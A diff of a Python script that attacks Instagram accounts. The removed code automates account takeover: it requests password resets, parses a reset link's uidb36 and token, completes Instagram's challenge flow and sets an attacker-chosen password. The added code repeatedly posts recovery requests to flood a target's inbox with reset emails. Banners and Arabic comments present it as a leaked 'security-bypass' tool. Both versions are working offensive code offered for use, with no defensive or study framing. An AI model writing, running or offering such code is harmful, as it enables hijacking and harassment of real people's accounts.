@@ -1,201 +1,55 @@
-#تبيع تنفضح وتنهان 
-
-#elkayootelasle
-
 import requests
-import random
-import string
-import uuid
-from datetime import datetime
-import os
-import time
-import webbrowser
-import subprocess
-import webbrowser
-# --- قائمة الألوان الأساسية ---
-R = '\033[1;31m' # أحمر (للأخطاء)
-G = '\033[1;32m' # أخضر (للنجاح)
-Y = '\033[1;33m' # أصفر (للتنبيهات)
-B = '\033[1;34m' # أزرق (للعناوين)
-P = '\033[1;35m' # بنفسجي (للجمالية)
-C = '\033[1;36m' # سماوي (للمعلومات)
-W = '\033[1;37m' # أبيض (للنصوص العادية)
-X = '\033[0m'    # إعادة ضبط (لإيقاف اللون)
+E = '\033[1;31m'
+A = '\033[1;33m'
+Q = '\033[1;34m'
+G = '\033[1;32m'
+W = '\033[1;33m'
+g ='='*60
+print(f"""{G}{g}                      
+	                    $$\                 
+	                    $$ |                
+	 $$$$$$\  $$\   $$\ $$ |  $$\  $$$$$$$\ 
+{E}	$$  __$$\ $$ |  $$ |$$ | $$  |$$  _____|
+{A}	$$ |  \__|$$ |  $$ |$$$$$$  / \$$$$$$\  
+{A}	$$ |      $$ |  $$ |$$  _$$<   \____$$\ 
+{E}	$$ |      \$$$$$$  |$$ | \$$\ $$$$$$$  |
+{G}	\__|       \______/ \__|  \__|\_______/ 
 
-# --- ألوان الخلفية (إذا احتجتها) ---
-BG_R = '\033[41m' # خلفية حمراء
-BG_G = '\033[42m' # خلفية خضراء
-
-import sys
-from datetime import datetime
-
-# حدد تاريخ الانتهاء هنا (السنة، الشهر، اليوم)
-EXPIRY_DATE = datetime(2036, 4, 21)
-
-def _verify():
-    # يتحقق الكود بصمت، إذا انتهى الوقت يغلق الأداة برسالة
-    if datetime.now() > EXPIRY_DATE:
-        print(B+"\n[!] حبيبي الغالي وقفت الاداه @elkayootelasle  .")
-        sys.exit()
-
-# استدعاء الدالة فوراً عند تشغيل السكريبت
-_verify()
-
-# --- تكملة كود الأداة الخاص بك تبدأ من هنا ---
-# import requests ... إلخ
-webbrowser.open('https://t.me/G0_R7')
-
-pas = "@elkayootelasle" #Change Your Password Here
-
-def _gDv():
-    aid = f"android-{''.join(random.choices(string.hexdigits.lower(), k=16))}"
-
-    ua = (
-        f"Instagram 394.0.0.46.81 Android "
-        f"({random.choice(['29/10', '30/11', '31/12'])}; "
-        f"{random.choice(['320dpi', '480dpi'])}; "
-        f"{random.choice(['720x1280', '1080x1920'])}; "
-        f"{random.choice(['samsung', 'xiaomi', 'google'])}; "
-        f"{random.choice(['SM-G975F', 'Mi-9T', 'Pixel-4'])}; "
-        f"en_US; {random.randint(100000000, 999999999)})"
-    )
-
-    wf = str(uuid.uuid4())
-    ts = int(datetime.now().timestamp())
-    pw = f"#PWD_INSTAGRAM:0:{ts}:{pas}"
-
-    return aid, ua, wf, pw
-
-
-def _hX(md="", ua=""):
-    return {
-        "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
-        "X-Bloks-Version-Id": "e061cacfa956f06869fc2b678270bef1583d2480bf51f508321e64cfb5cc12bd",
-        "X-Mid": md,
-        "User-Agent": ua,
-    }
-
-
-def _sRst(tag):
-    try:
-        url = "https://www.instagram.com/api/v1/web/accounts/account_recovery_send_ajax/"
-        headers = {
-            "user-agent": "Mozilla/5.0",
-            "content-type": "application/x-www-form-urlencoded",
-            "x-csrftoken": "umwHlWf6r3AGDowkZQb47m",
-            "x-instagram-ajax": "1018880011",
-            "x-requested-with": "XMLHttpRequest",
-        }
-        data = {"email_or_username": tag, "flow": "fxcal"}
-
-        return requests.post(url, headers=headers, data=data).json()
-
-    except Exception as e:
-        return {"ok": False, "error": str(e)}
-
-
-def make_headers(mid="", user_agent=""):
-    return {
-        "User-Agent": user_agent,
-        "X-Mid": mid,
-        "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
-        "X-Bloks-Version-Id": "e061cacfa956f06869fc2b678270bef1583d2480bf51f508321e64cfb5cc12bd",
-    }
-
-
-def _rLk(reset_link):
-    try:
-        ANDROID_ID, USER_AGENT, WATERFALL_ID, PASSWORD = _gDv()
-
-        uidb36 = reset_link.split("uidb36=")[1].split("&token=")[0]
-        token = reset_link.split("&token=")[1].split(":")[0]
-
-        url = "https://i.instagram.com/api/v1/accounts/password_reset/"
-        data = {
-            "source": "one_click_login_email",
-            "uidb36": uidb36,
-            "device_id": ANDROID_ID,
-            "token": token,
-            "waterfall_id": WATERFALL_ID
-        }
-
-        r = requests.post(url, headers=make_headers(user_agent=USER_AGENT), data=data)
-
-        if "user_id" not in r.text:
-            return {"success": False, "error": r.text}
-
-        mid = r.headers.get("Ig-Set-X-Mid")
-        resp = r.json()
-        print(resp)
-
-        user_id = resp.get("user_id")
-        cni = resp.get("cni")
-        nonce_code = resp.get("nonce_code")
-        challenge_context = resp.get("challenge_context")
-
-        url2 = "https://i.instagram.com/api/v1/bloks/apps/com.instagram.challenge.navigation.take_challenge/"
-        data2 = {
-            "user_id": str(user_id),
-            "cni": str(cni),
-            "nonce_code": str(nonce_code),
-            "bk_client_context": (
-                '{"bloks_version":"e061cacfa956f06869fc2b678270bef1583d2480bf51f508321e64cfb5cc12bd",'
-                '"styles_id":"instagram"}'
-            ),
-            "challenge_context": str(challenge_context),
-            "bloks_versioning_id": "e061cacfa956f06869fc2b678270bef1583d2480bf51f508321e64cfb5cc12bd",
-            "get_challenge": "true"
-        }
-
-        r2 = requests.post(url2, headers=make_headers(mid, USER_AGENT), data=data2).text
-
-        if str(cni) not in r2:
-            return {"success": False, "error": "Challenge failed"}
-
-        challenge_final = r2.replace("\\", "").split(f"(bk.action.i64.Const, {cni}), \"")[1].split(
-            "\", (bk.action.bool.Const, false)))"
-        )[0]
-
-        data3 = {
-            "is_caa": "False",
-            "cni": str(cni),
-            "challenge_context": challenge_final,
-            "bloks_versioning_id": "e061cacfa956f06869fc2b678270bef1583d2480bf51f508321e64cfb5cc12bd",
-            "enc_new_password1": PASSWORD,
-            "enc_new_password2": PASSWORD
-        }
-
-        ah = requests.post(url2, headers=make_headers(mid, USER_AGENT), data=data3)
-
-        new_password = PASSWORD.split(":")[-1]
-        return {"success": True, "password": new_password}
-
-    except Exception as e:
-        return {"success": False, "error": str(e)}
-
-
-def main():
-    print(C+":تم تسريب  ")
-    print(C+"اداه فك سكيور:")
-    print(G+"[1] Rest /user/gamil")
-    print(G+"[2] Link Resst")
-
-    choice = input(B+"Choose a number: ")
-
-    if choice == "1":
-        tg = input(Y+"Enter Email or Username: ")
-        print(_sRst(tg))
-
-    elif choice == "2":
-        link = input(Y+"Enter Reset Link: ")
-        print(_rLk(link))
-
-    else:
-        print(P+"Invalid Option")
-
-
-main()
-
-#تبيع تنفضح وتنهان 
-
-#elkayootelasle
+ The tool is completely free and from the developer of ruks
+{g}""")
+ruks1 =input(E+'['+A+'+'+E+']'+A+' Email :'+G)
+url = "https://www.instagram.com/accounts/account_recovery_send_ajax/"
+headers = {
+	        "accept": "*/*",
+	        "accept-encoding": "gzip,deflate,br",
+	        "accept-language": "ar,en-US;q=0.9,en;q=0.8",
+	        "content-length": "49",
+	        "content-type": "application/x-www-form-urlencoded",
+	        "origin": "https://www.instagram.com",
+	        "referer": "https://www.instagram.com/accounts/password/reset/",
+	        "user-agent": "Mozilla/5.0 (Windows NT 10.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.83 Safari/537.36",
+	        "x-csrftoken": "j4u26vxxC6D7eE63HhBde0ahZeN4mVfK",
+	        "x-ig-app-id": "936619743392459"
+	    }
+	    
+data = {"email_or_username":ruks1, "recaptcha_challenge_field": ""}
+RUKS =0
+if(not  '@' in ruks1 ):
+	print(f'{E}Please enter an {A}"email"{E} only{Q}')
+	exit(0)
+while True:
+	try:
+		RUKS+=1
+		ruks = requests.post(url, headers=headers, data=data)
+		
+		if ruks.status_code == 200:
+			print(f'{G}REST number {A}-{RUKS}-{G} has been connected')	
+		elif ruks.status_code == 400:			
+			print(f'{E}The process is completed {A}[GOOD]')
+			break
+		else:
+			print(f'{E}The process is completed {A}[Bad]')
+			break
+	except:
+		print(f'{W}There is an {E}error{W} in the process')
+		break     	  	       	    
